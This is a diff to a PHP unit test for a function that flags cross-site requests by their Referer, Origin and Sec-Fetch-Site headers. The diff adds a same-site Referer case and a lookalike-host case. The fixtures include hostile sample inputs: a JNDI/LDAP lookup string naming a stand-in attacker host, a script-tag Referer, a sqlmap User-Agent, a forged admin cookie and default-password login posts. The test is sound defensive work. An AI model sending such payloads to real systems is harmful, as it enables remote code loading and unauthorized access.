@@ -15,6 +15,7 @@ final class RequestInputTest extends TestCase
         foreach ([
             [['Sec-Fetch-Site' => 'cross-site'], true],
             [['Referer' => 'https://evil.example.net/page'], true],
+            [['Sec-Fetch-Site' => 'cross-site', 'Referer' => 'https://example.com/wp-login.php'], false],
             [['Origin' => 'https://evil.example.net'], true],
             [['Sec-Fetch-Site' => 'same-origin', 'Referer' => 'https://example.com/login'], false],
             [['Referer' => 'http://EXAMPLE.com:8080/', 'Host' => 'example.com:8080'], false],
@@ -86,6 +87,10 @@ final class RequestInputTest extends TestCase
         $this->t->assertTrue($byOtherSite(['headers' => $chrome + ['Referer' => 'https://evil.example.net/?q=<script>', 'Accept' => 'text/html']]));
         $this->t->assertTrue($byOtherSite(['headers' => $chrome, 'method' => 'POST', 'uri' => '/wp-login.php', 'postData' => ['log' => 'admin', 'pwd' => 'admin']]));
 
+        // No other website can make a browser name our own page as the sender
+        $login = ['method' => 'POST', 'uri' => '/wp-login.php', 'postData' => ['log' => 'editor', 'pwd' => 'editor1']];
+        $this->t->assertFalse($byOtherSite($login + ['headers' => $chrome + ['Referer' => 'https://example.com/wp-login.php']]), 'own Referer');
+        $this->t->assertTrue($byOtherSite($login + ['headers' => $chrome + ['Referer' => 'https://example.com.evil.example.net/wp-login.php']]), 'similar host');
         $this->t->assertFalse($byOtherSite(['headers' => ['User-Agent' => 'sqlmap/1.8#stable (https://sqlmap.org)']]), 'User-Agent');
         $this->t->assertFalse($byOtherSite(['headers' => $chrome + ['Cookie' => 'role=admin'], 'cookies' => ['role' => 'admin']]), 'Cookie');
         $this->t->assertFalse($byOtherSite(['headers' => $chrome + ['X-Api-Version' => '$' . '{jndi:ldap://evil.example.net/a}']]), 'other header');
